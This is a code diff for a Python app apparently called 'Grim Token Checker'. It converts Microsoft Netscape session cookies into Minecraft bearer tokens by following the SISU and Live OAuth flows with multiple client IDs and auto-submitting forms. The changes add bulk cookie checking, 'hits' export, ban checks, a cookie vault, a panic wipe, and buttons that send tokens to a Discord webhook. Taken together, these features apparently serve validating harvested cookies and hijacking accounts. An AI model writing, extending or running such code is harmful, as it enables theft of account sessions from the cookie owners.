@@ -37,9 +37,9 @@ import flet as ft
 
 # ===================== CONFIGURATION =====================
 APP_TITLE = "Grim Token Checker"
-APP_SUBTITLE = "v7.4 Token × Cookie"
-APP_VERSION = "7.4.0"
-APP_BUILD_NUMBER = 15
+APP_SUBTITLE = "v7.5 Token × Cookie"
+APP_VERSION = "7.5.0"
+APP_BUILD_NUMBER = 16
 
 OWNER_NAME = "Baba Totka"
 OWNER_DISCORD_USER = "godx_totka"
@@ -131,10 +131,24 @@ DEVELOPER_SUPPORT_DISCLOSURE = (
 # Easy-to-update What's New announcements (just add a dict at the top for future versions)
 WHATS_NEW_UPDATES = [
     {
+        "version": "v7.5.0",
+        "title": "Fixed MC Cookie Auth (SISU + Multi-Flow), Full Cookie Suite & Header Theme Toggle",
+        "date": "27 Dec 2026",
+        "is_new": True,
+        "description": (
+            "Rebuilt the Microsoft Netscape Cookie authentication engine with the official Minecraft.net "
+            "SISU (sisu.xboxlive.com) flow, manual hop-by-hop cookie-preserving redirects, base64 accessToken "
+            "decoding, automatic KMSI/interstitial form submission, and multi-client OAuth fallbacks. "
+            "Added Paste button, Send CV2, Open in Token Mode, live Ban Status cards, Copy Username/UUID/Raw Cookie, "
+            "Cookie Vault CV2 + .zip export, Ban Check sync to Cookie Vault, Panic Wipe + Login Key re-encryption "
+            "for Saved Cookies, Bulk Cookie Dedupe, and a quick Dark/Light toggle in the top header."
+        ),
+    },
+    {
         "version": "v7.4.0",
         "title": "Full MC Cookie Checker Mode, 1-Line Export Hits & Pro Concurrent Bulk Engine",
         "date": "27 Dec 2026",
-        "is_new": True,
+        "is_new": False,
         "description": (
             "Added full Minecraft Netscape Cookie Checker mode accessible from the 3-line drawer menu (Switch to Cookie Checker / Switch to Token Checker) with Single Cookie Check, Bulk Cookie Check (multi-.txt & .zip import), Cookie Ban Check, Encrypted Saved Cookies Vault, and Valid Cookies .zip export. Also added strict 1-token-per-line Export Hits in Bulk Check (pure valid tokens only, zero extra text) "
             "plus one-tap Copy Hits, separate Full Report export, and Saved Vault 1-line token export. "
@@ -1431,8 +1445,21 @@ def save_text_to_local_fallback(filename, text_data):
 
 
 
-# ===================== MINECRAFT NETSCAPE COOKIE CHECKER ENGINE =====================
+# ===================== MINECRAFT NETSCAPE COOKIE CHECKER ENGINE (v7.5 SISU + MULTI-FLOW) =====================
+SISU_LOGIN_URL = (
+    "https://sisu.xboxlive.com/connect/XboxLive/?state=login"
+    "&cobrandId=8058f65d-ce06-4c30-9559-473c9275a65d"
+    "&tid=896928775"
+    "&ru=https%3A%2F%2Fwww.minecraft.net%2Fen-us%2Flogin"
+    "&aid=1142970254"
+)
 MS_LIVE_OAUTH_URLS = [
+    (
+        "https://login.live.com/oauth20_authorize.srf?"
+        "client_id=00000000402b5328&response_type=token"
+        "&scope=service::user.auth.xboxlive.com::MBI_SSL"
+        "&redirect_uri=https://login.live.com/oauth20_desktop.srf&prompt=none"
+    ),
     (
         "https://login.live.com/oauth20_authorize.srf?"
         "client_id=00000000402b5328&response_type=token"
@@ -1442,6 +1469,12 @@ MS_LIVE_OAUTH_URLS = [
     (
         "https://login.live.com/oauth20_authorize.srf?"
         "client_id=00000000441cc96b&response_type=token"
+        "&scope=service::user.auth.xboxlive.com::MBI_SSL"
+        "&redirect_uri=https://login.live.com/oauth20_desktop.srf&prompt=none"
+    ),
+    (
+        "https://login.live.com/oauth20_authorize.srf?"
+        "client_id=000000004C12AE6F&response_type=token"
         "&scope=service::user.auth.xboxlive.com::MBI_SSL"
         "&redirect_uri=https://login.live.com/oauth20_desktop.srf"
     ),
@@ -1520,7 +1553,7 @@ def parse_netscape_cookies(raw_text):
     email = ""
     locale = ""
     country = ""
-    auth_names = {"__Host-MSAAUTHP", "WLSSC", "MSPAuth", "SDIDC", "JSHP", "RPSSecAuth"}
+    auth_names = {"__Host-MSAAUTHP", "WLSSC", "MSPAuth", "SDIDC", "JSHP", "RPSSecAuth", "ESTSAUTH", "ESTSAUTHPERSISTENT"}
     has_auth = False
 
     for c in cookies:
@@ -1528,12 +1561,7 @@ def parse_netscape_cookies(raw_text):
         val = c["value"]
         if nm in auth_names and val and val.lower() != "disabled":
             has_auth = True
-        if nm == "MSPPre" and not email:
-            dec = urllib.parse.unquote(val)
-            m_em = re.search(r"[A-Za-z0-9._%+-]+@[A-Za-z0-9.-]+\.[A-Za-z]{2,}", dec)
-            if m_em:
-                email = m_em.group(0)
-        elif nm == "JSHP" and not email:
+        if nm in ("MSPPre", "JSHP") and not email:
             dec = urllib.parse.unquote(val)
             m_em = re.search(r"[A-Za-z0-9._%+-]+@[A-Za-z0-9.-]+\.[A-Za-z]{2,}", dec)
             if m_em:
@@ -1585,53 +1613,268 @@ def split_bulk_cookie_blocks(raw_text, default_label="Pasted Cookie"):
     return out
 
 
-def _build_cookie_jar(cookies_list):
-    jar = CookieJar()
-    for c in cookies_list:
-        dom = c["domain"]
-        dom_dot = dom.startswith(".")
-        ck = Cookie(
-            version=0,
-            name=c["name"],
-            value=c["value"],
-            port=None,
-            port_specified=False,
-            domain=dom,
-            domain_specified=True,
-            domain_initial_dot=dom_dot,
-            path=c["path"] or "/",
-            path_specified=True,
-            secure=bool(c["secure"]),
-            expires=c["expires"] if c["expires"] > 0 else None,
-            discard=False,
-            comment=None,
-            comment_url=None,
-            rest={},
-            rfc2109=False,
-        )
-        jar.set_cookie(ck)
-    return jar
-
-
-class _TokenCaptureRedirectHandler(urllib.request.HTTPRedirectHandler):
-    def __init__(self):
-        super().__init__()
-        self.captured_location = ""
-
+class _NoRedirectHandler(urllib.request.HTTPRedirectHandler):
     def redirect_request(self, req, fp, code, msg, headers, newurl):
-        if "access_token=" in (newurl or ""):
-            self.captured_location = newurl
-            return None
-        return super().redirect_request(req, fp, code, msg, headers, newurl)
+        return None
 
 
-def _extract_access_token_from_url(url_str):
+class _SmartCookieStore:
+    """RFC-relaxed cookie store that never drops __Host-MSAAUTHP, SDIDC, or WLSSC across Microsoft hops."""
+    def __init__(self, initial_cookies):
+        self.cookies = []
+        for c in (initial_cookies or []):
+            self.cookies.append({
+                "domain": (c.get("domain") or "").lower().strip(),
+                "path": c.get("path") or "/",
+                "name": (c.get("name") or "").strip(),
+                "value": (c.get("value") or "").strip(),
+            })
+
+    def _domain_matches(self, cookie_domain, req_host):
+        cd = cookie_domain.lstrip(".").lower()
+        rh = req_host.lower()
+        if not cd or not rh:
+            return False
+        return rh == cd or rh.endswith("." + cd)
+
+    def header_for(self, url):
+        parsed = urllib.parse.urlparse(url)
+        host = (parsed.hostname or "").lower()
+        path = parsed.path or "/"
+        chosen = {}
+        for c in self.cookies:
+            if not c["name"]:
+                continue
+            if self._domain_matches(c["domain"], host):
+                cpath = c["path"] or "/"
+                if path.startswith(cpath) or cpath == "/":
+                    chosen[c["name"]] = c["value"]
+        return "; ".join(f"{k}={v}" for k, v in chosen.items())
+
+    def absorb_set_cookies(self, url, headers):
+        if not headers:
+            return
+        host = (urllib.parse.urlparse(url).hostname or "").lower()
+        try:
+            raw_list = headers.get_all("Set-Cookie") or []
+        except Exception:
+            raw_list = []
+        for sc in raw_list:
+            parts = [p.strip() for p in sc.split(";")]
+            if not parts or "=" not in parts[0]:
+                continue
+            name, val = parts[0].split("=", 1)
+            name, val = name.strip(), val.strip()
+            dom = host
+            path = "/"
+            for attr in parts[1:]:
+                al = attr.lower()
+                if al.startswith("domain="):
+                    dom = attr.split("=", 1)[1].strip().lower()
+                elif al.startswith("path="):
+                    path = attr.split("=", 1)[1].strip() or "/"
+            # Replace existing cookie with same domain+name
+            updated = False
+            for c in self.cookies:
+                if c["name"] == name and c["domain"].lstrip(".") == dom.lstrip("."):
+                    c["value"] = val
+                    c["path"] = path
+                    updated = True
+                    break
+            if not updated:
+                self.cookies.append({"domain": dom, "path": path, "name": name, "value": val})
+
+
+def _extract_sisu_or_rps_from_url(url_str):
+    """Return (kind, value) where kind is 'sisu_b64', 'rps', or ''."""
     if not url_str:
-        return ""
-    m = re.search(r"[#?&]access_token=([^&]+)", url_str)
-    if m:
-        return urllib.parse.unquote(m.group(1))
-    return ""
+        return "", ""
+    m_sisu = re.search(r"[#?&]accessToken=([^&\s]+)", url_str)
+    if m_sisu:
+        return "sisu_b64", urllib.parse.unquote(m_sisu.group(1))
+    m_rps = re.search(r"[#?&]access_token=([^&\s]+)", url_str)
+    if m_rps:
+        return "rps", urllib.parse.unquote(m_rps.group(1))
+    return "", ""
+
+
+def _decode_sisu_access_token(b64_token):
+    """Decode SISU base64 JSON array and return (uhs, xsts_token, xbl_token)."""
+    s = urllib.parse.unquote((b64_token or "").strip())
+    # Fix missing base64 padding
+    pad = (-len(s)) % 4
+    if pad:
+        s += "=" * pad
+    raw_bytes = None
+    for decoder in (base64.b64decode, base64.urlsafe_b64decode):
+        try:
+            raw_bytes = decoder(s)
+            break
+        except Exception:
+            continue
+    if not raw_bytes:
+        return "", "", ""
+    try:
+        items = json.loads(raw_bytes.decode("utf-8", errors="replace"))
+    except Exception:
+        return "", "", ""
+    if not isinstance(items, list):
+        return "", "", ""
+
+    uhs = ""
+    mc_xsts = ""
+    xbl_tok = ""
+    for obj in items:
+        if not isinstance(obj, dict):
+            continue
+        item_name = str(obj.get("ItemName") or "")
+        item_data = obj.get("ItemData") if isinstance(obj.get("ItemData"), dict) else obj
+        rp = str(item_data.get("RelyingParty") or obj.get("RelyingParty") or "").lower()
+        tok = str(item_data.get("Token") or obj.get("Token") or "")
+        dclaims = item_data.get("DisplayClaims") or obj.get("DisplayClaims") or {}
+        xui = dclaims.get("xui") if isinstance(dclaims, dict) else None
+        if isinstance(xui, list) and xui and isinstance(xui[0], dict) and xui[0].get("uhs"):
+            uhs = str(xui[0]["uhs"])
+        if "minecraftservices.com" in rp and tok:
+            mc_xsts = tok
+        elif ("auth.xboxlive.com" in rp or item_name.upper() == "XBL" or "xboxlive" in item_name.lower()) and tok and not xbl_tok:
+            xbl_tok = tok
+    return uhs, mc_xsts, xbl_tok
+
+
+def _extract_html_auto_form(html_body, current_url):
+    """Extract auto-submit form (fmHF / post.srf / sisu / KMSI) from Microsoft HTML pages."""
+    if not html_body:
+        return None, None
+    # Check for JS redirect to accessToken / access_token first
+    m_js = re.search(r"""(?:location\.replace|location\.href\s*=|window\.location\s*=)\s*\(?["']([^"']+)["']""", html_body, re.I)
+    if m_js:
+        u = m_js.group(1).replace("\u0026", "&").replace("&amp;", "&")
+        if u.startswith("http"):
+            return "REDIRECT", u
+
+    m_form = re.search(r'<form[^>]+action=["\']([^"\']+)["\'][^>]*>(.*?)</form>', html_body, re.I | re.S)
+    if not m_form:
+        return None, None
+    action = m_form.group(1).replace("&amp;", "&")
+    inner = m_form.group(2)
+    action_url = urllib.parse.urljoin(current_url, action)
+
+    # Do NOT auto-submit an empty password login form (that means cookie is dead!)
+    if re.search(r'type=["\']password["\']', inner, re.I) and "fmHF" not in html_body:
+        return None, None
+
+    fields = {}
+    for inp_m in re.finditer(r"<input\b([^>]+)>", inner, re.I):
+        attrs = inp_m.group(1)
+        m_n = re.search(r'name=["\']([^"\']+)["\']', attrs, re.I)
+        if not m_n:
+            continue
+        m_v = re.search(r'value=["\']([^"\']*)["\']', attrs, re.I)
+        fields[m_n.group(1)] = (m_v.group(1) if m_v else "").replace("&amp;", "&")
+
+    if not fields:
+        return None, None
+    return action_url, fields
+
+
+def _follow_ms_flow(start_url, cookie_store, max_hops=14):
+    """Manually follow Microsoft redirects & auto-submit forms while preserving all cookies.
+
+    Returns (kind, value, diag_note).
+    """
+    opener = urllib.request.build_opener(
+        urllib.request.HTTPSHandler(context=SSL_CONTEXT),
+        _NoRedirectHandler(),
+    )
+    base_headers = {
+        "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.0.0 Safari/537.36",
+        "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,*/*;q=0.8",
+        "Accept-Language": "en-US,en;q=0.9",
+        "Upgrade-Insecure-Requests": "1",
+    }
+
+    url = start_url
+    method = "GET"
+    post_data = None
+    diag = "No token redirect received"
+
+    for _ in range(max_hops):
+        kind, val = _extract_sisu_or_rps_from_url(url)
+        if kind:
+            return kind, val, "OK"
+
+        hdrs = dict(base_headers)
+        ck_hdr = cookie_store.header_for(url)
+        if ck_hdr:
+            hdrs["Cookie"] = ck_hdr
+        if method == "POST":
+            hdrs["Content-Type"] = "application/x-www-form-urlencoded"
+            hdrs["Origin"] = "https://login.live.com"
+
+        req = urllib.request.Request(url, data=post_data, headers=hdrs, method=method)
+        method = "GET"
+        post_data = None
+
+        status = 0
+        resp_headers = None
+        body = ""
+        try:
+            with opener.open(req, timeout=TIMEOUT_SECONDS) as resp:
+                status = resp.status
+                resp_headers = resp.headers
+                body = resp.read().decode("utf-8", errors="replace")
+        except urllib.error.HTTPError as herr:
+            status = herr.code
+            resp_headers = herr.headers
+            try:
+                body = herr.read().decode("utf-8", errors="replace")
+            except Exception:
+                body = ""
+        except Exception as exc:
+            return "", "", f"Network error: {exc}"
+
+        cookie_store.absorb_set_cookies(url, resp_headers)
+
+        # Check redirect Location
+        loc = resp_headers.get("Location") if resp_headers else None
+        if status in (301, 302, 303, 307, 308) and loc:
+            next_url = urllib.parse.urljoin(url, loc)
+            kind, val = _extract_sisu_or_rps_from_url(next_url)
+            if kind:
+                return kind, val, "OK"
+            if "error=login_required" in next_url or "error=interaction_required" in next_url:
+                return "", "", "Microsoft requires interactive sign-in (cookie expired/revoked)"
+            url = next_url
+            continue
+
+        # Check body for embedded accessToken / access_token or auto-submit form
+        if body:
+            kind, val = _extract_sisu_or_rps_from_url(body)
+            if kind:
+                return kind, val, "OK"
+            act, fields = _extract_html_auto_form(body, url)
+            if act == "REDIRECT" and fields:
+                url = fields
+                continue
+            if act and isinstance(fields, dict):
+                url = act
+                method = "POST"
+                post_data = urllib.parse.urlencode(fields).encode("utf-8")
+                continue
+
+            low = body.lower()
+            if "verify your identity" in low or "otc" in low or "two-step" in low or "security info" in low:
+                diag = "Microsoft 2FA / security verification triggered"
+            elif "account has been locked" in low or "abuse" in low:
+                diag = "Microsoft account is locked"
+            elif "sign in" in low and ("passwd" in low or "loginfmt" in low):
+                diag = "Cookie expired or revoked (Microsoft asked to sign in)"
+            else:
+                diag = f"Stopped at HTTP {status} ({urllib.parse.urlparse(url).hostname})"
+        break
+
+    return "", "", diag
 
 
 def _post_json_req(url, payload, headers=None):
@@ -1666,96 +1909,7 @@ def _fetch_mc_ownership(mc_token):
     return "Verified"
 
 
-def authenticate_mc_cookie(raw_cookie_text):
-    """Authenticate Microsoft Netscape cookie -> Xbox Live -> XSTS -> Minecraft Bearer Token."""
-    cookies, meta = parse_netscape_cookies(raw_cookie_text)
-    if not cookies:
-        raise LoginError("Invalid cookie format. Expected Netscape tab-separated Microsoft cookies.")
-
-    jar = _build_cookie_jar(cookies)
-    redir_handler = _TokenCaptureRedirectHandler()
-    opener = urllib.request.build_opener(
-        urllib.request.HTTPCookieProcessor(jar),
-        urllib.request.HTTPSHandler(context=SSL_CONTEXT),
-        redir_handler,
-    )
-    browser_headers = {
-        "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.0.0 Safari/537.36",
-        "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8",
-        "Accept-Language": "en-US,en;q=0.9",
-    }
-
-    rps_token = ""
-    last_err = "Cookie expired or missing Microsoft login session."
-
-    for oauth_url in MS_LIVE_OAUTH_URLS:
-        redir_handler.captured_location = ""
-        try:
-            req = urllib.request.Request(oauth_url, headers=browser_headers)
-            with opener.open(req, timeout=TIMEOUT_SECONDS) as resp:
-                final_url = resp.geturl() or ""
-                body = resp.read().decode("utf-8", errors="replace")
-            rps_token = _extract_access_token_from_url(redir_handler.captured_location) or _extract_access_token_from_url(final_url)
-
-            if not rps_token and body:
-                m_act = re.search(r'<form[^>]+action="([^"]+)"', body, re.I)
-                if m_act:
-                    form_url = m_act.group(1).replace("&amp;", "&")
-                    inputs = re.findall(r'<input[^>]+name="([^"]+)"[^>]*value="([^"]*)"', body, re.I)
-                    if inputs and ("live.com" in form_url or "xboxlive.com" in form_url):
-                        form_data = urllib.parse.urlencode(inputs).encode("utf-8")
-                        req2 = urllib.request.Request(form_url, data=form_data, headers={**browser_headers, "Content-Type": "application/x-www-form-urlencoded"})
-                        try:
-                            with opener.open(req2, timeout=TIMEOUT_SECONDS) as resp2:
-                                u2 = resp2.geturl() or ""
-                            rps_token = _extract_access_token_from_url(redir_handler.captured_location) or _extract_access_token_from_url(u2)
-                        except urllib.error.HTTPError:
-                            rps_token = _extract_access_token_from_url(redir_handler.captured_location)
-        except urllib.error.HTTPError as herr:
-            rps_token = _extract_access_token_from_url(redir_handler.captured_location)
-            if not rps_token and herr.headers:
-                rps_token = _extract_access_token_from_url(herr.headers.get("Location") or "")
-            if not rps_token:
-                last_err = f"Microsoft Live HTTP {herr.code}"
-        except Exception as exc:
-            rps_token = _extract_access_token_from_url(redir_handler.captured_location)
-            if not rps_token:
-                last_err = f"Microsoft Live error: {exc}"
-
-        if rps_token:
-            break
-
-    if not rps_token:
-        raise LoginError(f"Cookie dead / expired ({last_err}).")
-
-    xbl_token = ""
-    uhs = ""
-    for prefix in ("t=", "d="):
-        st, body = _post_json_req(
-            XBL_AUTH_URL,
-            {
-                "Properties": {
-                    "AuthMethod": "RPS",
-                    "SiteName": "user.auth.xboxlive.com",
-                    "RpsTicket": f"{prefix}{rps_token}",
-                },
-                "RelyingParty": "http://auth.xboxlive.com",
-                "TokenType": "JWT",
-            },
-        )
-        if st == 200:
-            try:
-                j = json.loads(body)
-                xbl_token = j.get("Token") or ""
-                uhs = (j.get("DisplayClaims") or {}).get("xui", [{}])[0].get("uhs", "")
-                if xbl_token and uhs:
-                    break
-            except Exception:
-                pass
-
-    if not xbl_token or not uhs:
-        raise LoginError("Xbox Live authentication failed (cookie session revoked).")
-
+def _exchange_xbl_to_xsts(xbl_token):
     st, body = _post_json_req(
         XSTS_AUTH_URL,
         {
@@ -1782,12 +1936,92 @@ def authenticate_mc_cookie(raw_cookie_text):
         except Exception:
             pass
         raise LoginError(f"XSTS auth failed (HTTP {st}).")
-
     try:
-        xsts_token = json.loads(body)["Token"]
+        j = json.loads(body)
+        uhs = (j.get("DisplayClaims") or {}).get("xui", [{}])[0].get("uhs", "")
+        return uhs, j["Token"]
     except Exception:
         raise LoginError("XSTS returned invalid token payload.")
 
+
+def authenticate_mc_cookie(raw_cookie_text):
+    """Authenticate Microsoft Netscape cookie -> SISU / Live OAuth -> Xbox Live -> XSTS -> Minecraft Bearer Token."""
+    cookies, meta = parse_netscape_cookies(raw_cookie_text)
+    if not cookies:
+        raise LoginError("Invalid cookie format. Expected Netscape tab-separated Microsoft cookies.")
+
+    uhs = ""
+    xsts_token = ""
+    rps_token = ""
+    last_diag = "Cookie expired or revoked"
+
+    # Method 1 (Primary): Official Minecraft.net / Xbox Live SISU Cookie Flow
+    sisu_store = _SmartCookieStore(cookies)
+    kind, val, diag = _follow_ms_flow(SISU_LOGIN_URL, sisu_store)
+    if kind == "sisu_b64":
+        s_uhs, s_mc_xsts, s_xbl = _decode_sisu_access_token(val)
+        if s_uhs and s_mc_xsts:
+            uhs, xsts_token = s_uhs, s_mc_xsts
+        elif s_xbl:
+            uhs, xsts_token = _exchange_xbl_to_xsts(s_xbl)
+    elif kind == "rps":
+        rps_token = val
+    elif diag:
+        last_diag = diag
+
+    # Method 2 (Fallback): Microsoft Live OAuth2 Desktop Flow across multiple client_ids
+    if not (uhs and xsts_token) and not rps_token:
+        for oauth_url in MS_LIVE_OAUTH_URLS:
+            oauth_store = _SmartCookieStore(cookies)
+            k2, v2, d2 = _follow_ms_flow(oauth_url, oauth_store)
+            if k2 == "rps":
+                rps_token = v2
+                break
+            elif k2 == "sisu_b64":
+                s_uhs, s_mc_xsts, s_xbl = _decode_sisu_access_token(v2)
+                if s_uhs and s_mc_xsts:
+                    uhs, xsts_token = s_uhs, s_mc_xsts
+                    break
+                elif s_xbl:
+                    uhs, xsts_token = _exchange_xbl_to_xsts(s_xbl)
+                    break
+            elif d2:
+                last_diag = d2
+
+    # Exchange RPS token -> Xbox Live -> XSTS if needed
+    if not (uhs and xsts_token):
+        if not rps_token:
+            raise LoginError(f"Cookie dead / expired ({last_diag}).")
+        xbl_token = ""
+        for prefix in ("d=", "t="):
+            st, body = _post_json_req(
+                XBL_AUTH_URL,
+                {
+                    "Properties": {
+                        "AuthMethod": "RPS",
+                        "SiteName": "user.auth.xboxlive.com",
+                        "RpsTicket": f"{prefix}{rps_token}",
+                    },
+                    "RelyingParty": "http://auth.xboxlive.com",
+                    "TokenType": "JWT",
+                },
+            )
+            if st == 200:
+                try:
+                    j = json.loads(body)
+                    xbl_token = j.get("Token") or ""
+                    uhs = (j.get("DisplayClaims") or {}).get("xui", [{}])[0].get("uhs", "")
+                    if xbl_token and uhs:
+                        break
+                except Exception:
+                    pass
+        if not xbl_token:
+            raise LoginError("Xbox Live authentication failed (cookie session revoked).")
+        x_uhs, xsts_token = _exchange_xbl_to_xsts(xbl_token)
+        if x_uhs:
+            uhs = x_uhs
+
+    # Final Step: Login with Xbox -> Minecraft Bearer Token
     st, body = _post_json_req(
         MC_XBOX_LOGIN_URL,
         {"identityToken": f"XBL3.0 x={uhs};{xsts_token}"},
@@ -2513,6 +2747,20 @@ def main(page: ft.Page):
         session["results"]["DonutSMP"] = ("IDLE", "Run Ban Check to test DonutSMP.", "—", "—")
         if single_token_box_ref["ctrl"] is not None:
             single_token_box_ref["ctrl"].value = ""
+        cookie_session.update({
+            "raw_cookie": "",
+            "token": None,
+            "name": None,
+            "uuid": None,
+            "email": "—",
+            "ownership": "—",
+            "country": "—",
+            "capes": [],
+            "donut": {"available": False, "money_fmt": "Unavailable", "shards_fmt": "—"},
+            "status": "No Cookie Loaded",
+            "msg": "",
+            "ok": None,
+        })
         render_shell_header()
         render_active_screen()
         toast("Active session cleared.")
@@ -2765,7 +3013,11 @@ def main(page: ft.Page):
                 if session["results"]["DonutSMP"][0] == "UNBANNED":
                     session["donut"] = fetch_donut_stats(session["name"], donut_pool)
 
-                save_current_to_vault(silent=True)
+                if app_mode["mode"] == "cookie" and cookie_session.get("token"):
+                    cookie_session["donut"] = session["donut"]
+                    save_current_cookie_to_vault(silent=True)
+                else:
+                    save_current_to_vault(silent=True)
                 toast("Ban check completed!", "#059669")
 
                 if app_settings["webhook_enabled"] and webhook_cfg["url"]:
@@ -4370,11 +4622,13 @@ def main(page: ft.Page):
                 return
             panic_state["armed"] = False
             saved_tokens.clear()
+            saved_cookies.clear()
             webhook_cfg["url"] = ""
             donut_pool["official_keys"].clear()
             donut_pool["donutstats_keys"].clear()
             donut_pool["custom_endpoints"].clear()
             storage_remove(STORAGE_KEY_VAULT_ENC)
+            storage_remove(STORAGE_KEY_COOKIE_VAULT_ENC)
             storage_remove(STORAGE_KEY_WEBHOOK_ENC)
             storage_remove(STORAGE_KEY_DONUT_POOL_ENC)
             storage_remove(STORAGE_KEY_DONUT_KEY_ENC)
@@ -4397,6 +4651,7 @@ def main(page: ft.Page):
             sec_state["active_pin"] = res
             sec_state["vault_key"] = derive_vault_key(device_salt, res)
             persist_saved_tokens()
+            persist_saved_cookies()
             persist_webhook_url()
             persist_donut_key()
             key_input.value = ""
@@ -4413,6 +4668,7 @@ def main(page: ft.Page):
             sec_state["active_pin"] = ""
             sec_state["vault_key"] = derive_vault_key(device_salt, "")
             persist_saved_tokens()
+            persist_saved_cookies()
             persist_webhook_url()
             persist_donut_key()
             render_active_screen()
@@ -4662,7 +4918,7 @@ def main(page: ft.Page):
                             ft.Row(
                                 [
                                     ft.ElevatedButton(
-                                        "Import Cookie .txt",
+                                        "Import .txt",
                                         icon=ICONS.UPLOAD_FILE,
                                         bgcolor=th["accent_soft"],
                                         color=th["accent"],
@@ -4671,6 +4927,17 @@ def main(page: ft.Page):
                                             dialog_title="Select Netscape Cookie .txt",
                                             allow_multiple=False,
                                             allowed_extensions=["txt"],
+                                        ),
+                                    ),
+                                    ft.ElevatedButton(
+                                        "Paste",
+                                        icon=ICONS.CONTENT_COPY,
+                                        bgcolor=th["surface_subtle"],
+                                        color=th["text_primary"],
+                                        on_click=lambda _: (
+                                            cookie_session.__setitem__("raw_cookie", page.get_clipboard() or ""),
+                                            render_active_screen(),
+                                            toast("Pasted cookie from clipboard!", "#059669"),
                                         ),
                                     ),
                                     ft.ElevatedButton(
@@ -4786,6 +5053,60 @@ def main(page: ft.Page):
                                     ),
                                 ],
                                 spacing=8,
+                            ),
+                            ft.Row(
+                                [
+                                    ft.ElevatedButton(
+                                        "Send CV2",
+                                        icon=ICONS.SEND,
+                                        bgcolor=th["accent_soft"],
+                                        color=th["accent"],
+                                        expand=True,
+                                        disabled=not logged,
+                                        on_click=lambda _: (
+                                            toast("Configure Webhook URL in Settings first.", "#D97706")
+                                            if not webhook_cfg["url"]
+                                            else threading.Thread(
+                                                target=lambda: toast(
+                                                    send_discord_cv2_webhook(
+                                                        webhook_cfg["url"],
+                                                        category="Cookie Manual CV2",
+                                                        display_name=cookie_session["name"],
+                                                        account_id=cookie_session["uuid"],
+                                                        token=cookie_session["token"],
+                                                        account_status=f"Valid Cookie ({cookie_session['ownership']})",
+                                                        hypixel_res=session["results"]["Hypixel"],
+                                                        donut_res=session["results"]["DonutSMP"],
+                                                        capes=cookie_session["capes"],
+                                                        donut_stats=cookie_session["donut"],
+                                                        emojis=cv2_emojis,
+                                                        attach_token_file=app_settings["attach_token_file"],
+                                                    )[1],
+                                                    "#059669",
+                                                ),
+                                                daemon=True,
+                                            ).start()
+                                        ),
+                                    ),
+                                    ft.ElevatedButton(
+                                        "Use in Token Mode",
+                                        icon=ICONS.LOGIN,
+                                        bgcolor=th["surface_subtle"],
+                                        color=th["text_primary"],
+                                        expand=True,
+                                        disabled=not logged,
+                                        on_click=lambda _: switch_app_mode("token"),
+                                    ),
+                                ],
+                                spacing=8,
+                            ),
+                            ft.Row(
+                                [
+                                    stat_tile("HYPIXEL", session["results"]["Hypixel"][0], "#10B981" if session["results"]["Hypixel"][0] == "UNBANNED" else ("#EF4444" if session["results"]["Hypixel"][0] in ("BANNED", "BLOCKED") else None)),
+                                    stat_tile("DONUTSMP", session["results"]["DonutSMP"][0], "#10B981" if session["results"]["DonutSMP"][0] == "UNBANNED" else ("#EF4444" if session["results"]["DonutSMP"][0] in ("BANNED", "BLOCKED") else None)),
+                                    stat_tile("COUNTRY", cookie_session.get("country", "—")),
+                                ],
+                                spacing=6,
                             ),
                         ],
                         spacing=10,
@@ -5283,6 +5604,35 @@ def main(page: ft.Page):
                                         ft.ElevatedButton("Load", icon=ICONS.LOGIN, bgcolor=th["accent_soft"], color=th["accent"], expand=True, on_click=_mk_load(item)),
                                         ft.IconButton(icon=ICONS.COPY, icon_color="#10B981", tooltip="Copy MC Token", on_click=lambda _, t=item.get("token", ""): copy_text(t, "MC Token", sensitive=True)),
                                         ft.IconButton(icon=ICONS.KEY, icon_color=th["accent"], tooltip="Copy Raw Cookie", on_click=lambda _, c=item.get("raw_cookie", ""): copy_text(c, "Raw Cookie", sensitive=True)),
+                                        ft.IconButton(
+                                            icon=ICONS.SEND,
+                                            icon_color=th["accent"],
+                                            tooltip="Send CV2 Webhook",
+                                            on_click=lambda _, en=item: (
+                                                toast("Configure Webhook URL in Settings first.", "#D97706")
+                                                if not webhook_cfg["url"]
+                                                else threading.Thread(
+                                                    target=lambda: toast(
+                                                        send_discord_cv2_webhook(
+                                                            webhook_cfg["url"],
+                                                            category="Cookie Vault CV2",
+                                                            display_name=en.get("name"),
+                                                            account_id=en.get("uuid"),
+                                                            token=en.get("token"),
+                                                            account_status=f"Saved Cookie ({en.get('ownership', 'Verified')})",
+                                                            hypixel_res=(en.get("hypixel_tag", "IDLE"), en.get("hypixel_detail", ""), "—", "—"),
+                                                            donut_res=(en.get("donut_tag", "IDLE"), en.get("donut_detail", ""), "—", "—"),
+                                                            capes=en.get("capes") or [],
+                                                            donut_stats={"available": en.get("donut_money", "Unavailable") != "Unavailable", "money_fmt": en.get("donut_money", "Unavailable"), "shards_fmt": en.get("donut_shards", "—")},
+                                                            emojis=cv2_emojis,
+                                                            attach_token_file=app_settings["attach_token_file"],
+                                                        )[1],
+                                                        "#059669",
+                                                    ),
+                                                    daemon=True,
+                                                ).start()
+                                            ),
+                                        ),
                                         ft.IconButton(icon=ICONS.DELETE_OUTLINE, icon_color="#EF4444", tooltip="Delete", on_click=_mk_del(real_idx, uname)),
                                     ],
                                     spacing=4,
@@ -5301,6 +5651,20 @@ def main(page: ft.Page):
                         section_label(f"SAVED COOKIES ({len(filtered)}/{len(saved_cookies)})"),
                         ft.Row(
                             [
+                                ft.IconButton(
+                                    icon=ICONS.SAVE,
+                                    icon_color=th["accent"],
+                                    icon_size=20,
+                                    tooltip="Export Filtered Cookies (.zip)",
+                                    on_click=lambda _: (
+                                        (lambda res: toast(f"Saved ZIP → {res[0]}", "#059669") if res[0] else toast(res[1], "#D97706"))(
+                                            export_valid_cookies_zip(
+                                                [{"ok": True, "name": it.get("name"), "raw_cookie": it.get("raw_cookie", "")} for _, it in filtered],
+                                                filename=f"vault_{cat.lower()}_cookies.zip",
+                                            )
+                                        )
+                                    ),
+                                ),
                                 ft.IconButton(
                                     icon=ICONS.DOWNLOAD,
                                     icon_color="#10B981",
@@ -5575,7 +5939,7 @@ def main(page: ft.Page):
                                     color=th["text_primary"],
                                 ),
                                 ft.Text(
-                                    "COOKIE MODE • v7.4" if is_cookie else APP_SUBTITLE.upper(),
